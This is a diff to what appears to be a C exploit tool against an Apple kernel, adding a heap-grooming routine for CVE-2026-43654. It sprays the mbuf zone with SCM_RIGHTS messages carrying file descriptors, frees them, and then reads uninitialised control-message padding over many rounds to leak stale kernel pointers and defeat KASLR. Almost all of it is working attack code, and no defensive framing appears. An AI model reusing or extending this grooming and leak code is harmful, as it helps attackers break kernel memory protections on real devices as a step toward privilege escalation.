@@ -491,6 +491,7 @@ static void ipv6_send_raw(const uint8_t *pkt, size_t len)
 }
 
 static void cmsg_leak_test(void);
+static void groom_kaslr_probe(void);
 
 static void ipv6_recon(void)
 {
@@ -513,6 +514,7 @@ static void ipv6_recon(void)
 
     // CVE-2026-43654: CMSG padding leak - local, safe, do first
     cmsg_leak_test();
+    groom_kaslr_probe();
 
     const int port = 45678;
     int rx = socket(AF_INET6, SOCK_DGRAM, 0);
@@ -1169,6 +1171,115 @@ static void cmsg_leak_test(void)
     }
     printf("[i] 43654: leak done nonzero=%d/%d\n", nz, tot);
     close(udp);
+}
+
+// ===== CVE-2026-43654 groom: SCM_RIGHTS fileglob* -> heap KASLR =====
+// Port of apple-lol groom_kaslr.c. Strategy: saturate mbuf zone with
+// SCM_RIGHTS cmsgs carrying fileglob* pointers, free them (zfree_nozero
+// keeps data), then leak CMSG padding which overlaps stale pointer bytes.
+#ifndef SO_TIMESTAMP_MONOTONIC
+#define SO_TIMESTAMP_MONOTONIC 0x0800
+#endif
+#ifndef SO_TIMESTAMP
+#define SO_TIMESTAMP 0x0400
+#endif
+
+#define GROOM_PAIRS 64
+#define GROOM_NFDS  4
+#define GROOM_ROUNDS 24
+
+static void groom_mbufs(void)
+{
+    int gfds[GROOM_NFDS];
+    for (int i = 0; i < GROOM_NFDS; i++) {
+        gfds[i] = open("/dev/null", O_RDONLY);
+        if (gfds[i] < 0) gfds[i] = socket(AF_INET, SOCK_DGRAM, 0);
+    }
+    int (*pairs)[2] = malloc(GROOM_PAIRS * 2 * sizeof(int));
+    int n = 0;
+    for (int i = 0; i < GROOM_PAIRS; i++) {
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, pairs[i]) < 0) break;
+        char dummy = 'X';
+        struct iovec iov = { &dummy, 1 };
+        char ctrl[CMSG_SPACE(GROOM_NFDS * sizeof(int))];
+        memset(ctrl, 0, sizeof(ctrl));
+        struct msghdr msg; memset(&msg, 0, sizeof(msg));
+        msg.msg_iov = &iov; msg.msg_iovlen = 1;
+        msg.msg_control = ctrl; msg.msg_controllen = sizeof(ctrl);
+        struct cmsghdr *cm = CMSG_FIRSTHDR(&msg);
+        cm->cmsg_level = SOL_SOCKET;
+        cm->cmsg_type = SCM_RIGHTS;
+        cm->cmsg_len = CMSG_LEN(GROOM_NFDS * sizeof(int));
+        memcpy(CMSG_DATA(cm), gfds, GROOM_NFDS * sizeof(int));
+        if (sendmsg(pairs[i][0], &msg, 0) < 0) { close(pairs[i][0]); close(pairs[i][1]); continue; }
+        n++;
+    }
+    printf("[i] 43654g: groomed %d socketpairs with SCM_RIGHTS\n", n);
+    for (int i = 0; i < n; i++) {
+        char dummy; struct iovec iov = { &dummy, 1 };
+        char ctrl[256]; struct msghdr msg; memset(&msg, 0, sizeof(msg));
+        msg.msg_iov = &iov; msg.msg_iovlen = 1;
+        msg.msg_control = ctrl; msg.msg_controllen = sizeof(ctrl);
+        recvmsg(pairs[i][1], &msg, 0);
+        close(pairs[i][0]); close(pairs[i][1]);
+    }
+    for (int i = 0; i < GROOM_NFDS; i++) close(gfds[i]);
+    free(pairs);
+    printf("[i] 43654g: freed, mbuf magazine holds stale fileglob*\n");
+}
+
+// one leak round; mode selects cmsg layout (alignment shift)
+// mode 0: RECVTTL+RECVTOS ; mode 1: +SO_TIMESTAMP_MONOTONIC ; mode 2: +SO_TIMESTAMP
+static void leak_round_g(int mode)
+{
+    int udp = socket(AF_INET, SOCK_DGRAM, 0);
+    if (udp < 0) return;
+    int on = 1;
+    setsockopt(udp, IPPROTO_IP, IP_RECVTTL, &on, sizeof(on));
+    setsockopt(udp, IPPROTO_IP, 27 /* IP_RECVTOS */, &on, sizeof(on));
+    if (mode == 1) setsockopt(udp, SOL_SOCKET, SO_TIMESTAMP_MONOTONIC, &on, sizeof(on));
+    if (mode == 2) setsockopt(udp, SOL_SOCKET, SO_TIMESTAMP, &on, sizeof(on));
+    struct sockaddr_in sa = {0};
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    sa.sin_port = htons(45678);
+    if (bind(udp, (struct sockaddr *)&sa, sizeof(sa)) < 0) { close(udp); return; }
+    char payload[8] = "G";
+    sendto(udp, payload, sizeof(payload), 0, (struct sockaddr *)&sa, sizeof(sa));
+    unsigned char ctrl[1024]; char buf[64];
+    struct iovec iov = { buf, sizeof(buf) };
+    struct msghdr m; memset(&m, 0, sizeof(m));
+    m.msg_iov = &iov; m.msg_iovlen = 1;
+    m.msg_control = ctrl; m.msg_controllen = sizeof(ctrl);
+    if (recvmsg(udp, &m, 0) > 0) {
+        // walk cmsgs, compute each cmsg's offset inside control buffer
+        char *base = (char *)ctrl;
+        for (struct cmsghdr *c = CMSG_FIRSTHDR(&m); c;
+             c = CMSG_NXTHDR(&m, c)) {
+            size_t dlen = c->cmsg_len - ((char *)CMSG_DATA(c) - (char *)c);
+            size_t pad = CMSG_SPACE(dlen) - c->cmsg_len;
+            if (pad > 0 && pad <= 8) {
+                long off = (char *)c - base;
+                unsigned char *ps = (unsigned char *)c + c->cmsg_len;
+                printf("[i] 43654g m%d off=%ld lvl=%d type=%d pad=%zu: %02x%02x%02x%02x\n",
+                       mode, off, c->cmsg_level, c->cmsg_type, pad,
+                       ps[0], pad>1?ps[1]:0, pad>2?ps[2]:0, pad>3?ps[3]:0);
+            }
+        }
+    }
+    close(udp);
+}
+
+static void groom_kaslr_probe(void)
+{
+    printf("[i] 43654g: SCM_RIGHTS groom start\n");
+    groom_mbufs();
+    for (int r = 0; r < GROOM_ROUNDS; r++) {
+        leak_round_g(0);
+        leak_round_g(1);
+        leak_round_g(2);
+    }
+    printf("[i] 43654g: groom leak done\n");
 }
 
 // ===== App shell =====
